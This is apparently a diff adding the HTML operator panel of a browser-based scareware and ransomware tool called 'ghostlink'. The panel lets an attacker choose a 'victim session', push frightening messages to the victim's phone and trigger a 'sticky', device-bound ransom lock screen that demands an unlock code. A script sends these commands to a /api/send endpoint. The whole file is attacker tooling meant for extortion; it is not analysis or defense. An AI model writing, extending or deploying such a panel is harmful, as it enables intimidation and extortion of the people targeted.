@@ -1,0 +1,63 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>ghostlink — control</title>
+<style>
+body{background:#0d1117;color:#c9d1d9;font:14px/1.5 ui-monospace,monospace;padding:18px;max-width:760px;margin:auto}
+h1{color:#7ee787;font-size:18px;border-bottom:1px solid #30363d;padding-bottom:8px}
+h2{color:#79c0ff;font-size:14px;margin:20px 0 8px}
+label{display:block;color:#8b949e;font-size:12px;margin:10px 0 4px}
+input,textarea,select{width:100%;background:#161b22;border:1px solid #30363d;color:#c9d1d9;
+  padding:9px;border-radius:6px;font:13px ui-monospace,monospace}
+textarea{min-height:70px;resize:vertical}
+button{background:#238636;border:0;color:#fff;padding:10px 16px;border-radius:6px;
+  font-weight:600;cursor:pointer;margin-top:10px}
+button.red{background:#da3633}
+button.blue{background:#1f6feb}
+.row{display:flex;gap:10px}.row>*{flex:1}
+.card{background:#161b22;border:1px solid #30363d;border-radius:8px;padding:14px;margin:12px 0}
+.note{color:#8b949e;font-size:12px}
+#out{color:#7ee787;font-size:12px;margin-top:8px;min-height:16px}
+a{color:#58a6ff}
+</style></head><body>
+<h1>ghostlink — remote control</h1>
+<p class="note">Pick a victim session, then send a message or lock their screen.
+<a href="/dash">← hits</a></p>
+
+<div class="card">
+  <label>Victim session (sid)</label>
+  <input id="sid" placeholder="paste sid from hits log">
+  <p class="note">sid is in <code>hits.jsonl</code> under <code>cmd</code> rows, or ask them to open the link.</p>
+</div>
+
+<div class="card">
+  <h2>Write on their phone</h2>
+  <textarea id="msg" placeholder="e.g. Your files are being encrypted. Stay on this page."></textarea>
+  <button class="blue" onclick="send('msg')">Send message</button>
+</div>
+
+<div class="card">
+  <h2>Ransom lock screen</h2>
+  <label>Unlock key shown to victim (they must type this to escape)</label>
+  <input id="code" value="GL-4821-XZ">
+  <button class="red" onclick="send('ransom')">🔒 Lock their screen</button>
+  <button class="blue" onclick="send('release')">🔓 Release lock</button>
+  <p class="note">Lock is sticky and device-bound — it survives reloads, private tabs and browser switches, and re-locks until you press Release.</p>
+</div>
+
+<div id="out"></div>
+
+<script>
+async function send(kind){
+  const sid=document.getElementById("sid").value.trim();
+  if(!sid) return document.getElementById("out").textContent="⚠ enter a sid first";
+  const val = kind==="msg" ? document.getElementById("msg").value
+            : kind==="release" ? "" : document.getElementById("code").value;
+  const r = await fetch("/api/send",{method:"POST",headers:{"Content-Type":"application/json"},
+    body:JSON.stringify({sid,kind,val})});
+  const j = await r.json();
+  document.getElementById("out").textContent = j.ok
+    ? "✓ queued — delivers within 3s" : "✗ "+(j.err||"failed");
+}
+</script>
+</body></html>
